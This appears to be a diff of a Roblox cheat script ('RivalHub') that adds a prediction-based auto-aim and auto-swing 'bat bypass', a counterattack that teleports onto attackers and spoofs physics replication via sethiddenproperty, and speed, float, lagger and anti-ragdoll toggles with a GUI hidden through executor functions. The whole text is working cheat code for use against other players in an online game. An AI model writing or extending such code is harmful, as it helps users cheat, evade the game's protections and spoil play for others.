+    if root then pcall(function() root.AssemblyAngularVelocity = Vector3.zero end) end
+    orBV2ResetTarget()
+    ORBatBypassV2.lastActivationTime = 0
+    if mobSetBatBypassV2 then mobSetBatBypassV2(false) end
+end
+local function startORBatBypassV2()
+    if ORBatBypassV2.on then return end
+    if ORBatBypassV2.conn then pcall(function() ORBatBypassV2.conn:Disconnect() end); ORBatBypassV2.conn = nil end
+
+    -- Evita que los otros controles de movimiento/ataque compitan con este módulo.
+    if autoBatEnabled and disableAutoBat then pcall(disableAutoBat) end
+    if autoLeftEnabled then autoLeftEnabled = false; if stopAutoLeft then pcall(stopAutoLeft) end end
+    if autoRightEnabled then autoRightEnabled = false; if stopAutoRight then pcall(stopAutoRight) end end
+    if _G.__RivalHubIsBatV2 and _G.__RivalHubIsBatV2() then pcall(_G.__RivalHubStopBatV2) end
+
+    local char = LP.Character
+    local humanoid = char and char:FindFirstChildOfClass("Humanoid")
+    local root = char and char:FindFirstChild("HumanoidRootPart")
+    if not humanoid or not root then return end
+    orBV2ResetTarget()
+    ORBatBypassV2.on = true
+    humanoid.AutoRotate = false
+
+    local tool = orBV2FindBat()
+    if tool and tool.Parent ~= char then pcall(function() humanoid:EquipTool(tool) end) end
+
+    if not ORBatBypassV2.pingConn then
+        local generation = {}
+        ORBatBypassV2.pingConn = generation
+        task.spawn(function()
+            while ORBatBypassV2.pingConn == generation do
+                pcall(orBV2UpdatePing)
+                task.wait(0.5)
+            end
+        end)
+    end
+
+    ORBatBypassV2.conn = RunService.RenderStepped:Connect(function(deltaTime)
+        if not ORBatBypassV2.on then stopORBatBypassV2(); return end
+        local currentChar = LP.Character
+        local currentRoot = currentChar and currentChar:FindFirstChild("HumanoidRootPart")
+        local currentHum = currentChar and currentChar:FindFirstChildOfClass("Humanoid")
+        if not currentRoot or not currentHum or currentHum.Health <= 0 then stopORBatBypassV2(); return end
+        currentHum.AutoRotate = false
+        root, humanoid = currentRoot, currentHum
+
+        tool = currentChar:FindFirstChildOfClass("Tool") or orBV2FindBat()
+        if tool and tool.Parent ~= currentChar then pcall(function() currentHum:EquipTool(tool) end) end
+
+        local nextTarget = orBV2ClosestPlayer(root)
+        if nextTarget ~= ORBatBypassV2.targetPlayer then orBV2ResetTarget() end
+        ORBatBypassV2.targetPlayer = nextTarget
+        local targetChar = ORBatBypassV2.targetPlayer and ORBatBypassV2.targetPlayer.Character
+        local targetRoot = targetChar and targetChar:FindFirstChild("HumanoidRootPart")
+        local targetHum = targetChar and targetChar:FindFirstChildOfClass("Humanoid")
+        if not targetRoot or not targetHum or targetHum.Health <= 0 then orBV2ResetTarget(); return end
+
+        local targetPos = targetRoot.Position
+        local safeDt = math.max(deltaTime, 1 / 240)
+        if ORBatBypassV2.lastTargetPos then
+            local rawVelocity = (targetPos - ORBatBypassV2.lastTargetPos) / safeDt
+            local velocityDelta = rawVelocity - ORBatBypassV2.targetVelocity
+            if velocityDelta.Magnitude > ORBatBypassV2CFG.MAX_VELOCITY_CHANGE then
+                rawVelocity = ORBatBypassV2.targetVelocity + velocityDelta.Unit * ORBatBypassV2CFG.MAX_VELOCITY_CHANGE
+            end
+            local horizontal = Vector3.new(rawVelocity.X, 0, rawVelocity.Z)
+            if horizontal.Magnitude > ORBatBypassV2CFG.MAX_HORIZONTAL_VELOCITY then
+                horizontal = horizontal.Unit * ORBatBypassV2CFG.MAX_HORIZONTAL_VELOCITY
+                rawVelocity = Vector3.new(horizontal.X, rawVelocity.Y, horizontal.Z)
+            end
+            orBV2Push(ORBatBypassV2.accelerationHistory,
+                (rawVelocity - ORBatBypassV2.targetVelocity) / safeDt, 4)
+            orBV2Push(ORBatBypassV2.velocityHistory, rawVelocity, 8)
+            ORBatBypassV2.targetVelocity = rawVelocity
+            ORBatBypassV2.smoothedVelocity =
+                ORBatBypassV2.smoothedVelocity:Lerp(rawVelocity, ORBatBypassV2CFG.VELOCITY_SMOOTHING)
+        end
+        ORBatBypassV2.lastTargetPos = targetPos
+
+        local airborne = targetHum.FloorMaterial == Enum.Material.Air
+        ORBatBypassV2.airborneTime = airborne and (ORBatBypassV2.airborneTime + safeDt) or 0
+        if airborne and ORBatBypassV2.airborneTime >= ORBatBypassV2CFG.MIN_AIRBORNE_TIME then
+            orBV2Push(ORBatBypassV2.aerialVelocityHistory, ORBatBypassV2.targetVelocity, 6)
+        elseif not airborne then
+            ORBatBypassV2.aerialVelocityHistory = {}
+        end
+
+        local predictionVelocity = ORBatBypassV2.smoothedVelocity
+        if airborne and #ORBatBypassV2.aerialVelocityHistory > 0 then
+            local aerial = orBV2Average(ORBatBypassV2.aerialVelocityHistory)
+            predictionVelocity = Vector3.new(aerial.X, ORBatBypassV2.targetVelocity.Y, aerial.Z)
+                * ORBatBypassV2CFG.AIR_CONTROL_FACTOR
+        end
+
+        local quickTurn = false
+        local horizontalVelocity = Vector3.new(ORBatBypassV2.targetVelocity.X, 0, ORBatBypassV2.targetVelocity.Z)
+        if horizontalVelocity.Magnitude > 5 then
+            local direction = horizontalVelocity.Unit
+            if ORBatBypassV2.previousDirection and ORBatBypassV2.previousDirection:Dot(direction) < 0.5 then
+                quickTurn = tick() - ORBatBypassV2.lastDirectionChangeTime
+                    < ORBatBypassV2CFG.DIRECTION_CHANGE_DETECTION_TIME
+                ORBatBypassV2.lastDirectionChangeTime = tick()
+            end
+            ORBatBypassV2.previousDirection = direction
+        end
+
+        local serverDelay = ORBatBypassV2.currentPing + ORBatBypassV2CFG.SERVER_TICKRATE
+        if quickTurn then serverDelay *= ORBatBypassV2CFG.QUICK_DIRECTION_CHANGE_MULTIPLIER end
+        local predicted = targetPos + predictionVelocity * serverDelay
+            + orBV2Average(ORBatBypassV2.accelerationHistory)
+                * ORBatBypassV2CFG.ACCELERATION_PREDICTION_WEIGHT * serverDelay * serverDelay * 0.5
+        local leadTime = ORBatBypassV2CFG.PREDICTION_TIME * 1.1
+        if airborne then
+            predicted += predictionVelocity * leadTime
+                + Vector3.new(0, -0.5 * ORBatBypassV2CFG.GRAVITY * leadTime * leadTime, 0)
+        else
+            predicted += predictionVelocity * leadTime
+        end
+        local flatPrediction = Vector3.new(predictionVelocity.X, 0, predictionVelocity.Z)
+        if flatPrediction.Magnitude > 1 then predicted += flatPrediction.Unit * ORBatBypassV2CFG.PREDICT_AHEAD end
+
+        local toTarget = predicted - root.Position
+        orBV2Aim(root, toTarget)
+        if (targetPos - root.Position).Magnitude <= ORBatBypassV2CFG.ACTIVATE_DISTANCE
+            and tick() - ORBatBypassV2.lastActivationTime >= 0.3 then
+            if tool then pcall(function() tool:Activate() end) end
+            ORBatBypassV2.lastActivationTime = tick()
+        end
+        if toTarget.Magnitude > ORBatBypassV2CFG.MIN_FOLLOW_DISTANCE then
+            root.AssemblyLinearVelocity = toTarget.Unit * ORBatBypassV2CFG.FOLLOW_SPEED
+        else
+            root.AssemblyLinearVelocity = Vector3.new(0, root.AssemblyLinearVelocity.Y * 0.5, 0)
+        end
+    end)
+end
+_G.__ORBatBypassV2Stop = stopORBatBypassV2
+LP.CharacterRemoving:Connect(function()
+    if ORBatBypassV2.on then stopORBatBypassV2() end
+end)
+
+function createMobilePanel()
+    local panel = Instance.new("ScreenGui")
+    panel.Name = "RivalHubMobilePanel"
+    panel.ResetOnSpawn = false
+    panel.ZIndexBehavior = Enum.ZIndexBehavior.Sibling
+    panel.IgnoreGuiInset = true
+    panel.DisplayOrder = 40
+    pcall(function() if syn and syn.protect_gui then syn.protect_gui(panel) end end)
+    local okPanel = pcall(function() panel.Parent = game:GetService("CoreGui") end)
+    if not okPanel then panel.Parent = LP:WaitForChild("PlayerGui") end
+
+    local BTN_W, BTN_H = 108, 32
+    local buttons = {}
+    local buttonNames = {"DropBR", "AutoLeft", "AutoBat", "AutoRight", "TpDown", "InstantReset", "Carry", "Lagger1", "Lagger2", "BatV2", "Float"}
+    local buttonTexts = {"DROP BR", "AUTO LEFT", "BAT BYPASS", "AUTO RIGHT", "TP DOWN", "INSTA RESET", "CARRY SPD", "LAGGER NORMAL", "LAGGER CARRY", "TP BATE", "FLOAT"}
+
+    local function createButton(name, text, order, isToggle, callback)
+        local btn = MVPUI.new("TextButton", panel, {Name = name, Size = UDim2.fromOffset(BTN_W, BTN_H),
+            BackgroundColor3 = Color3.fromRGB(8, 22, 48), BorderSizePixel = 0, Text = "",
+            AutoButtonColor = false, Active = true, ZIndex = 10})
+        local saved = savedButtonPositions[name]
+        local x, y = getDefaultButtonPosition(name)
+        btn.Position = UDim2.fromOffset(saved and tonumber(saved.X) or x, saved and tonumber(saved.Y) or y)
+        MVPUI.round(btn, 12)
+        local buttonArtwork = MVPUI.new("ImageLabel", btn, {Name = "ButtonBackgroundArtwork", Size = UDim2.fromScale(1, 1),
+            Position = UDim2.fromScale(0, 0), BackgroundTransparency = 1, Image = "", ImageTransparency = 0.22,
+            ScaleType = Enum.ScaleType.Crop, Visible = false, ZIndex = 10})
+        MVPUI.round(buttonArtwork, 9)
+        MVPUI.new("UIGradient", btn, {Name = "BtnGrad", Rotation = 90,
+            Color = ColorSequence.new(Color3.fromRGB(18, 55, 120), Color3.fromRGB(6, 18, 42))})
+        MVPUI.stroke(btn, Color3.fromRGB(70, 160, 255), 0.2, 1.6)
+        local dot = MVPUI.text(btn, "◉", UDim2.fromOffset(3, 8), UDim2.fromOffset(14, 14), 12,
+            Color3.fromRGB(140, 140, 150), 12)
+        dot.ZIndex = 12
+        dot.Name = "StatusDot"
+        dot.Font = Enum.Font.GothamBold
+        local label = MVPUI.text(btn, text, UDim2.fromOffset(5, 1), UDim2.new(1, -10, 0, 30), 14,
+            Color3.fromRGB(245, 245, 250), 11)
+        label.ZIndex = 12
+        label.Name = "TextLabel"
+        label.Font = Enum.Font.GothamBlack
+        label.TextXAlignment = Enum.TextXAlignment.Center
+        label.TextWrapped = false
+        label.TextTruncate = Enum.TextTruncate.None
+        local status = MVPUI.text(btn, "OFF", UDim2.fromOffset(6, 23), UDim2.new(1, -12, 0, 8), 6,
+            Color3.fromRGB(150, 150, 160), 11)
+        status.ZIndex = 12
+        status.Name = "Status"
+        status.TextXAlignment = Enum.TextXAlignment.Center
+        local modeFactor = 1
+        local scale = MVPUI.new("UIScale", btn, {Scale = floatingButtonScale * modeFactor})
+        table.insert(_floatingUIScales, scale)
+        local active = false
+        local function setActive(value)
+            active = value == true
+            btn:SetAttribute("MobActive", active)
+            paintFloatingBtn(btn, active)
+        end
+        local pointer, dragStart, origin, moved = nil, nil, nil, 0
+        local function currentVisualScale()
+            return floatingButtonScale
+        end
+        local function clampPosition(pos)
+            local camera = Workspace.CurrentCamera
+            if not camera then return pos end
+            local viewport = camera.ViewportSize
+            local isMobile = mobileButtonMode == "MOBILE"
+            local width = (isMobile and 70 or BTN_W) * currentVisualScale()
+            local height = (isMobile and 70 or BTN_H) * currentVisualScale()
+            return UDim2.fromOffset(_clamp(pos.X.Offset, 6, math.max(6, viewport.X - width - 6)),
+                _clamp(pos.Y.Offset, 6, math.max(6, viewport.Y - height - 6)))
+        end
+        local function finish(input)
+            if not pointer then return end
+            if pointer.UserInputType == Enum.UserInputType.Touch and input ~= pointer then return end
+            if pointer.UserInputType == Enum.UserInputType.MouseButton1 and input.UserInputType ~= Enum.UserInputType.MouseButton1 then return end
+            pointer = nil
+            MVPUI.activeInput = nil
+            _isDraggingButton = false
+            TS:Create(scale, TweenInfo.new(0.12), {Scale = currentVisualScale()}):Play()
+            if moved < 8 then
+                if name == "AutoLeft" or name == "AutoRight" or name == "BatV2" or name == "AutoBat" then
+                    -- No BAT BYPASS V2 floating button is present.
+                end
+                local ok, err = pcall(callback, setActive, active)
+                if not ok then warn("[MVP Button] " .. name .. ": " .. tostring(err)) end
+            elseif not uiLocked and not mobileButtonsLocked then
+                savedButtonPositions[name] = {X = btn.Position.X.Offset, Y = btn.Position.Y.Offset}
+            end
+            paintFloatingBtn(btn, active)
+            pcall(saveAllSettings, true)
+        end
+        btn.InputBegan:Connect(function(input)
+            if MVPUI.activeInput then return end
+            if input.UserInputType ~= Enum.UserInputType.MouseButton1 and input.UserInputType ~= Enum.UserInputType.Touch then return end
+            pointer, dragStart, origin, moved = input, input.Position, btn.Position, 0
+            MVPUI.activeInput = input
+            _isDraggingButton = true
+            TS:Create(scale, TweenInfo.new(0.09), {Scale = currentVisualScale() * 0.95}):Play()
+        end)
+        local moveConn = UIS.InputChanged:Connect(function(input)
+            if not pointer then return end
+            if pointer.UserInputType == Enum.UserInputType.Touch then
+                if input ~= pointer then return end
+            elseif input.UserInputType ~= Enum.UserInputType.MouseMovement then return end
+            local delta = input.Position - dragStart
+            moved = math.max(moved, delta.Magnitude)
+            if moved >= 8 and not uiLocked and not mobileButtonsLocked then
+                btn.Position = clampPosition(UDim2.fromOffset(origin.X.Offset + delta.X, origin.Y.Offset + delta.Y))
+            end
+        end)
+        local endConn = UIS.InputEnded:Connect(finish)
+        btn.InputEnded:Connect(finish)
+        btn.Destroying:Connect(function()
+            moveConn:Disconnect(); endConn:Disconnect()
+            if pointer then MVPUI.activeInput = nil; _isDraggingButton = false end
+        end)
+        btn.Position = clampPosition(btn.Position)
+        buttons[name] = {btn = btn, setActive = setActive, label = label, clampPosition = clampPosition, scale = scale, artwork = buttonArtwork, dot = dot, status = status}
+        setActive(false)
         return setActive
     end
 
@@ -7323,20 +11692,67 @@ function createMobilePanel()
                 setActive(true)
                 task.delay(0.2, function() setActive(false) end)
             end
-        elseif name == "Carry" then
-            callback = function() toggleCarryMode() end
-        elseif name == "Lagger1" then
-            callback = function() setLaggerNormalMode(not laggerToggled) end
-        elseif name == "Lagger2" then
-            callback = function() setLaggerCarryMode(not laggerCarryToggled) end
-        elseif name == "InstaReset" then
+        elseif name == "InstantReset" then
             callback = function(setActive)
                 setActive(true)
-                if triggerInstaReset then triggerInstaReset() end
-                task.delay(0.2, function() setActive(false) end)
+                instantReset()
+                task.delay(0.35, function() setActive(false) end)
+            end
+        elseif name == "Carry" then
+            callback = function(setActive)
+                if not speedMode then
+                    speedMode = true; laggerToggled = false; laggerCarryToggled = false; setActive(true)
+                    if buttons.Lagger1 and buttons.Lagger1.setActive then buttons.Lagger1.setActive(false) end
+                    if buttons.Lagger2 and buttons.Lagger2.setActive then buttons.Lagger2.setActive(false) end
+                else
+                    speedMode = false; setActive(false)
+                end
+                refreshSpeedModeLabel()
+                if _G.__RivalHubApplySpeedNow then pcall(_G.__RivalHubApplySpeedNow) end
+            end
+        elseif name == "Lagger1" then
+            callback = function(setActive)
+                if speedMode then speedMode = false; if mobSetCarry then mobSetCarry(false) end end
+                if not laggerToggled then
+                    laggerToggled = true; laggerCarryToggled = false; setActive(true)
+                    if buttons.Lagger2 and buttons.Lagger2.setActive then buttons.Lagger2.setActive(false) end
+                else
+                    laggerToggled = false; setActive(false)
+                end
+                refreshSpeedModeLabel()
+                if _G.__RivalHubApplySpeedNow then pcall(_G.__RivalHubApplySpeedNow) end
+            end
+        elseif name == "Lagger2" then
+            callback = function(setActive)
+                if speedMode then speedMode = false; if mobSetCarry then mobSetCarry(false) end end
+                if not laggerCarryToggled then
+                    laggerCarryToggled = true; laggerToggled = false; setActive(true)
+                    if buttons.Lagger1 and buttons.Lagger1.setActive then buttons.Lagger1.setActive(false) end
+                else
+                    laggerCarryToggled = false; setActive(false)
+                end
+                refreshSpeedModeLabel()
+                if _G.__RivalHubApplySpeedNow then pcall(_G.__RivalHubApplySpeedNow) end
+            end
+        elseif name == "BatV2" then
+            callback = function(setActive)
+                if not _G.__RivalHubIsBatV2() then
+                    _G.__RivalHubStartBatV2()
+                    setActive(true)
+                else
+                    _G.__RivalHubStopBatV2()
+                    setActive(false)
+                end
+            end
+        elseif name == "Float" then
+            callback = function(setActive)
+                if _G.__RivalHubFloatToggle then
+                    _G.__RivalHubFloatToggle()
+                end
+                setActive(_G.__RivalHubFloatIsRunning and _G.__RivalHubFloatIsRunning() or false)
             end
         end
-        local setActive = createButton(name, text, true, callback)
+        local setActive = createButton(name, text, i-1, true, callback)
         if name == "AutoBat" then mobSetAutoBat = setActive end
         if name == "AutoLeft" then mobSetAutoLeft = setActive end
         if name == "AutoRight" then mobSetAutoRight = setActive end
@@ -7345,7 +11761,59 @@ function createMobilePanel()
         if name == "Carry" then mobSetCarry = setActive end
         if name == "Lagger1" then mobSetLagger1 = setActive end
         if name == "Lagger2" then mobSetLagger2 = setActive end
+        if name == "BatV2" then mobSetBatV2 = setActive end
+        if name == "Float" then mobSetFloat = setActive end
     end
+
+    local function refreshButtonArtwork()
+        local asset = "rbxassetid://" .. tostring(backgroundImages[backgroundIndex] or backgroundImages[1])
+        if MVPUI.progressArtwork then
+            MVPUI.progressArtwork.Image = asset
+            MVPUI.progressArtwork.Visible = backgroundButtonsEnabled
+        end
+        if progressFill then progressFill.BackgroundTransparency = backgroundButtonsEnabled and 0.28 or 0 end
+        for _, entry in pairs(buttons) do
+            if entry.artwork then
+                entry.artwork.Image = asset
+                entry.artwork.Visible = backgroundButtonsEnabled
+            end
+        end
+    end
+    MVPUI.refreshMobileButtonBackgrounds = refreshButtonArtwork
+    setMobileButtonMode = function(mode)
+        local isMobile = mode == "MOBILE"
+        local factor = isMobile and 1 or 1
+        for _, entry in pairs(buttons) do
+            if entry.scale then entry.scale.Scale = floatingButtonScale * factor end
+            if entry.btn then
+                entry.btn.Size = isMobile and UDim2.fromOffset(70, 70) or UDim2.fromOffset(BTN_W, BTN_H)
+                local corner = entry.btn:FindFirstChildOfClass("UICorner")
+                if corner then corner.CornerRadius = UDim.new(0, isMobile and 14 or 9) end
+                if entry.artwork then
+                    local artCorner = entry.artwork:FindFirstChildOfClass("UICorner")
+                    if artCorner then artCorner.CornerRadius = UDim.new(0, isMobile and 14 or 9) end
+                end
+                if entry.label then
+                    entry.label.Position = isMobile and UDim2.fromOffset(4, 15) or UDim2.fromOffset(5, 1)
+                    entry.label.Size = isMobile and UDim2.new(1, -8, 0, 34) or UDim2.new(1, -10, 0, 30)
+                    entry.label.TextSize = isMobile and 11 or 14
+                    entry.label.TextWrapped = isMobile
+                end
+                if entry.dot then
+                    entry.dot.Visible = not isMobile
+                end
+                if entry.status then
+                    entry.status.Position = isMobile and UDim2.new(0, 4, 1, -17) or UDim2.fromOffset(6, 23)
+                    entry.status.Size = isMobile and UDim2.new(1, -8, 0, 10) or UDim2.new(1, -12, 0, 8)
+                end
+            end
+            if entry.btn and entry.clampPosition then entry.btn.Position = entry.clampPosition(entry.btn.Position) end
+        end
+        refreshButtonArtwork()
+    end
+    setMobileButtonMode(mobileButtonMode)
+    refreshButtonArtwork()
+    panel.Enabled = mobileButtonsEnabled
 
     if buttons.AutoBat and buttons.AutoBat.setActive then buttons.AutoBat.setActive(autoBatEnabled) end
     if buttons.AutoLeft and buttons.AutoLeft.setActive then buttons.AutoLeft.setActive(autoLeftEnabled) end
@@ -7353,8 +11821,192 @@ function createMobilePanel()
     if buttons.Carry and buttons.Carry.setActive then buttons.Carry.setActive(speedMode) end
     if buttons.Lagger1 and buttons.Lagger1.setActive then buttons.Lagger1.setActive(laggerToggled) end
     if buttons.Lagger2 and buttons.Lagger2.setActive then buttons.Lagger2.setActive(laggerCarryToggled) end
+    if buttons.BatV2 and buttons.BatV2.setActive then
+        buttons.BatV2.setActive(_G.__RivalHubIsBatV2 and _G.__RivalHubIsBatV2() or false)
+    end
+    if buttons.Float and buttons.Float.setActive then
+        buttons.Float.setActive(_G.__RivalHubFloatIsRunning and _G.__RivalHubFloatIsRunning() or false)
+    end
 
+    local viewportConn
+    if Workspace.CurrentCamera then
+        viewportConn = Workspace.CurrentCamera:GetPropertyChangedSignal("ViewportSize"):Connect(function()
+            for _, entry in pairs(buttons) do entry.btn.Position = entry.clampPosition(entry.btn.Position) end
+        end)
+    end
+    panel.Destroying:Connect(function() if viewportConn then viewportConn:Disconnect() end end)
     return panel
+end
+
+batCounterV2Enabled = false
+batCounterV2Debounce = false
+batCounterV2Conn = nil
+batCounterV2HitCooldown = false
+BAT_COUNTER_V2_SWING_CD = 0.08
+setBatCounterV2Visual = nil
+
+local _batCounterV2OriginalTpState = false
+local _batCounterV2SuppressCount = 0
+local _lastBatCounterV2Time = 0
+local _batCounterV2Cooldown = 0.01
+
+local function isPlayerRagdolled(player)
+    if not player or not player.Character then return false end
+    local hum = player.Character:FindFirstChildOfClass("Humanoid")
+    if not hum then return false end
+    local state = hum:GetState()
+    return state == Enum.HumanoidStateType.Physics or state == Enum.HumanoidStateType.Ragdoll or state == Enum.HumanoidStateType.FallingDown
+end
+
+local function hasAnimalEquipped(player)
+    if not player or not player.Character then return false end
+    for _, child in ipairs(player.Character:GetChildren()) do
+        if child:IsA("Tool") then
+            if child:FindFirstChild("Handle") or child.Name:find("Animal") or child.Name:find("Pet") then return true end
+        end
+    end
+    return false
+end
+
+local function getAttackingPlayerWithAnimal()
+    local myChar = LP.Character
+    if not myChar then return nil end
+    local myRoot = myChar:FindFirstChild("HumanoidRootPart")
+    if not myRoot then return nil end
+    local closest, minDist = nil, _huge
+    for _, plr in ipairs(Players:GetPlayers()) do
+        if plr ~= LP and plr.Character then
+            if not hasAnimalEquipped(plr) then continue end
+            local tRoot = plr.Character:FindFirstChild("HumanoidRootPart")
+            local hum = plr.Character:FindFirstChildOfClass("Humanoid")
+            if tRoot and hum and hum.Health > 0 then
+                local dist = (tRoot.Position - myRoot.Position).Magnitude
+                if dist < 12 and dist < minDist then
+                    minDist = dist; closest = plr
+                end
+            end
+        end
+    end
+    return closest
+end
+
+local function getBatV2Counter()
+    local char = LP.Character
+    if not char then return nil end
+    for _, child in ipairs(char:GetChildren()) do
+        if child:IsA("Tool") then
+            local name = child.Name:lower()
+            if name:find("bat") or name:find("slap") or name:find("sword") or name:find("knife") then return child end
+        end
+    end
+    local bp = LP:FindFirstChildOfClass("Backpack")
+    if bp then
+        for _, child in ipairs(bp:GetChildren()) do
+            if child:IsA("Tool") then
+                local name = child.Name:lower()
+                if name:find("bat") or name:find("slap") or name:find("sword") or name:find("knife") then
+                    child.Parent = char
+                    return child
+                end
+            end
+        end
+    end
+    if bp then
+        for _, child in ipairs(bp:GetChildren()) do
+            if child:IsA("Tool") then child.Parent = char; return child end
+        end
+    end
+    return nil
+end
+
+local function tryHitBatCounterV2()
+    if batCounterV2HitCooldown then return end
+    batCounterV2HitCooldown = true
+    pcall(function()
+        local bat = getBatV2Counter()
+        if bat then
+            bat:Activate()
+            local ev = bat:FindFirstChildWhichIsA("RemoteEvent")
+            if ev then ev:FireServer() end
+        end
+    end)
+    task.delay(BAT_COUNTER_V2_SWING_CD, function() batCounterV2HitCooldown = false end)
+end
+
+local function executeBatCounterV2()
+    local now = _tick()
+    if now - (_lastBatCounterV2Time or 0) < (_batCounterV2Cooldown or 0.01) then return end
+    if batCounterV2Debounce then return end
+    batCounterV2Debounce = true
+    _lastBatCounterV2Time = now
+    local attacker = getAttackingPlayerWithAnimal()
+    if not attacker then batCounterV2Debounce = false; return end
+    if isPlayerRagdolled(attacker) then batCounterV2Debounce = false; return end
+    if not hasAnimalEquipped(attacker) then batCounterV2Debounce = false; return end
+    local function doCounterHit()
+        local char = LP.Character
+        if not char then return end
+        local hrp = char:FindFirstChild("HumanoidRootPart")
+        if not hrp then return end
+        local attChar = attacker.Character
+        if not attChar then return end
+        local attRoot = attChar:FindFirstChild("HumanoidRootPart")
+        if not attRoot then return end
+        if not hasAnimalEquipped(attacker) then batCounterV2Debounce = false; return end
+        if sethiddenproperty then sethiddenproperty(hrp, "PhysicsRepRootPart", attRoot) end
+        local targetPos = attRoot.Position + _V3new(0, 0.9, 0)
+        if (hrp.Position - targetPos).Magnitude > 8 then hrp.CFrame = _CFnew(targetPos) end
+        tryHitBatCounterV2()
+        task.delay(0.05, function() tryHitBatCounterV2() end)
+        task.delay(0.1, function() tryHitBatCounterV2() end)
+    end
+    doCounterHit()
+    task.delay(0.2, function()
+        batCounterV2Debounce = false
+    end)
+end
+
+function stopBatCounterV2()
+    if batCounterV2Conn then
+        batCounterV2Conn:Disconnect()
+        batCounterV2Conn = nil
+    end
+    batCounterV2Debounce = false
+    batCounterV2HitCooldown = false
+end
+
+function startBatCounterV2()
+    if batCounterV2Conn then return end
+    batCounterV2Conn = RunService.Heartbeat:Connect(function()
+        if not batCounterV2Enabled then return end
+        if batCounterV2Debounce then return end
+        local character = LP.Character
+        if not character then return end
+        local humanoid = character:FindFirstChildOfClass("Humanoid")
+        if not humanoid or humanoid.Health <= 0 then return end
+        local state = humanoid:GetState()
+        local isBeingAttacked = state == Enum.HumanoidStateType.Physics or
+                               state == Enum.HumanoidStateType.Ragdoll or
+                               state == Enum.HumanoidStateType.FallingDown or
+                               state == Enum.HumanoidStateType.GettingUp or
+                               state == Enum.HumanoidStateType.Stunned
+        if isBeingAttacked then
+            local attacker = getAttackingPlayerWithAnimal()
+            if attacker then
+                if not isPlayerRagdolled(attacker) then
+                    if hasAnimalEquipped(attacker) then
+                        executeBatCounterV2()
+                    end
+                end
+            end
+        end
+    end)
+end
+
+function toggleBatCounterV2()
+    batCounterV2Enabled = not batCounterV2Enabled
+    if batCounterV2Enabled then startBatCounterV2() else stopBatCounterV2() end
+    return batCounterV2Enabled
 end
 
 function updateUIFromLoaded()
@@ -7364,40 +12016,60 @@ function updateUIFromLoaded()
     if radInput then radInput.Text = tostring(CONFIG.STEAL_RANGE) end
     if laggerBox then laggerBox.Text = tostring(LAGGER_SPEED) end
     if lagger2Box then lagger2Box.Text = tostring(LAGGER_CARRY_SPEED) end
+    if batSpeedBox then batSpeedBox.Text = tostring(BYPASS_AIMBOT_SPEED) end
     if uiScaleBox then uiScaleBox.Text = tostring(uiScaleValue) end
-    if buttonScaleBox then buttonScaleBox.Text = tostring(_floor(floatingButtonScale * 100)) end
-    if batAimbotSpeedBox then batAimbotSpeedBox.Text = tostring(AIMBOT_SPEED) end
     if dropModeBtnRef then dropModeBtnRef.Text = dropMode == 1 and "Fling" or "Jump Drop" end
     if bodyLockRangeBox then bodyLockRangeBox.Text = tostring(bodyLockRange) end
+    if infJumpModeBtn then infJumpModeBtn.Text = string.upper(InfiniteJump.mode == "manual" and "manual" or "hold") end
+    if autoStealModeBtn then autoStealModeBtn.Text = autoStealMode end
     refreshSpeedModeLabel()
+
+    local savedInfJumpEnabled = InfiniteJump.enabled == true
+    InfiniteJump.stop()
+    if savedInfJumpEnabled then
+        InfiniteJump.start()
+        if infJumpSetVisual then infJumpSetVisual(true) end
+    elseif infJumpSetVisual then
+        infJumpSetVisual(false)
+    end
 
     for _, ref in ipairs(keyButtonRefs) do
         local entry = ref.entry
-        local label = getKeybindDisplayName(entry)
+        local label = (entry.gp and entry.gp.Name) or (entry.kb and entry.kb.Name) or "None"
         ref.btn.Text = label
     end
 
     if savedProgressBarPos and pbFrame then
-        local xs, xo = savedProgressBarPos.XScale or 0.5, savedProgressBarPos.XOffset or -120
-        local ys, yo = savedProgressBarPos.YScale or 1, savedProgressBarPos.YOffset or -32
-        if xs == 0.5 and xo == -120 and ys == 1 and yo == -32 then
-            xo, yo = 0, -24
-        end
-        pbFrame.Position = UDim2.new(xs, xo, ys, yo)
+        local cam = Workspace.CurrentCamera
+        local vp = cam and cam.ViewportSize or Vector2.new(1280, 720)
+        local sx = tonumber(savedProgressBarPos.XScale) or 0
+        local ox = tonumber(savedProgressBarPos.XOffset) or 16
+        local sy = tonumber(savedProgressBarPos.YScale) or 0
+        local oy = tonumber(savedProgressBarPos.YOffset) or 16
+        local absX = math.clamp(sx * vp.X + ox, 6, math.max(6, vp.X - 80))
+        local absY = math.clamp(sy * vp.Y + oy, 6, math.max(6, vp.Y - 40))
+        pbFrame.Position = UDim2.fromOffset(absX, absY)
     end
 
+    applyBackgroundMode(backgroundMode)
     applyFloatingButtonScale()
+    if MVPUI.fit then MVPUI.fit() end
+    if MVPUI.motorLabel then MVPUI.motorLabel.Text = useVenixCarryEngine and "Carry Boost" or "Direct" end
+    if autoTpSetVisual then autoTpSetVisual(autoTpDownEnabled) end
+    setAutoTpDown(autoTpDownEnabled)
+    if MVPUI.carrySetter then MVPUI.carrySetter(MVPVenixCarry.softStealEnabled) end
+    if MVPUI.carrySpeedBox then MVPUI.carrySpeedBox.Text = tostring(MVPVenixCarry.softStealSpeed) end
+    if MVPUI.carryRadiusBox then MVPUI.carryRadiusBox.Text = tostring(MVPVenixCarry.softStealRadius) end
+    if MVPUI.effectsSetter then MVPUI.effectsSetter(MVPUI.effects) end
+    if MVPUI.lockButtonsSetter then MVPUI.lockButtonsSetter(mobileButtonsLocked) end
 
     if uiLocked and setLockUIVisual then setLockUIVisual(true) end
 
-    if infJumpEnabled then InfiniteJump.start() else InfiniteJump.stop() end
-    if setInfJumpVisual then setInfJumpVisual(infJumpEnabled) end
-
-    if antiRagdollMode == "on" then
-        if setAntiRagVisual then setAntiRagVisual(true) end
-        startAntiRagdoll()
+    if antiRagdollMode == "v1" or antiRagdollMode == "v2" then
+        if _G.updateAntiRagdollUI then _G.updateAntiRagdollUI(antiRagdollMode) end
+        setAntiRagdollMode(antiRagdollMode)
     else
-        if setAntiRagVisual then setAntiRagVisual(false) end
+        if _G.updateAntiRagdollUI then _G.updateAntiRagdollUI("off") end
     end
 
     if antiDieEnabled then
@@ -7407,7 +12079,23 @@ function updateUIFromLoaded()
         if setAntiDieVisual then setAntiDieVisual(false) end
     end
 
+    if antiBatEnabled then
+        if setAntiBatVisual then setAntiBatVisual(true) end
+        startAntiBat()
+    else
+        if setAntiBatVisual then setAntiBatVisual(false) end
+    end
+
+    if antiFlingEnabled then
+        if setAntiFlingVisual then setAntiFlingVisual(true) end
+        startAntiFling()
+    else
+        if setAntiFlingVisual then setAntiFlingVisual(false) end
+        stopAntiFling()
+    end
+
